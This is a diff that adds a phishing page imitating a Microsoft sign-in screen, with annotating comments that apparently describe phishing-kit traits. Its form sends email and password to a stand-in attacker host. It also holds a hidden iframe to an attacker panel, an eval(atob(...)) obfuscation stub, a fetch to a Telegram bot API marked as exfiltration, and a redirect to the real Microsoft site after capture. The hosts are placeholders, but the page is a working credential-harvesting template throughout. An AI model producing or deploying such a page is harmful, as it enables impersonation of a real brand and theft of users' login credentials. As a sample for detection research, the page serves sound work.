@@ -1,0 +1,32 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Microsoft — Account Sign In</title>
+</head>
+<body>
+<header>
+  <img src="https://login.microsoftonline.com/logo.png" alt="Microsoft">
+  <h1>Sign in</h1>
+</header>
+<main>
+  <p>Your session has expired. Please sign in again.</p>
+  <!-- Credential form POSTing to an unrelated host -->
+  <form action="https://collect.example-attacker.tld/grab.php" method="post">
+    <label>Email <input type="email" name="email" required></label>
+    <label>Password <input type="password" name="password" required></label>
+    <button type="submit">Sign in</button>
+  </form>
+</main>
+<!-- Hidden iframe loading a kit-style admin path -->
+<iframe src="https://example-attacker.tld/admin/panel.php" width="0" height="0" style="display:none"></iframe>
+<script>
+  // Obfuscated payload typical of off-the-shelf kits
+  eval(atob("dmFyIGEgPSAxOw=="));
+  // Telegram exfil — common in Storm-1567 variants
+  fetch("https://api.telegram.org/bot1234567890:ABCDEFGHIJKLMNOP_qrstuvwxyz/sendMessage?chat_id=-100&text=cred");
+  // Redirect to legit brand after capture
+  setTimeout(function(){ window.location.href = "https://www.microsoft.com/"; }, 1000);
+</script>
+</body>
+</html>
